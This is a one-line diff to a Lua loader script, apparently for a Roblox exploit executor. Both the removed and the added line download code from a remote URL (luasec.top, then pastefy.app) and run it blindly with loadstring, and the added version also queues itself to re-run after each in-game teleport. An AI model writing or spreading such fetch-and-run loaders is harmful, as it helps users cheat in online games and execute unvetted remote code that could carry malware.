@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/601b4640a0bfa2816dc43c9a5cea4b1a.lua"))()
+local SCRIPT_URL = "https://pastefy.app/INxnmP2g/raw" local queueTeleport = queue_on_teleport or queueonteleport or queueteleport if queueTeleport then queueTeleport( ('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL) ) end loadstring(game:HttpGet(SCRIPT_URL))()
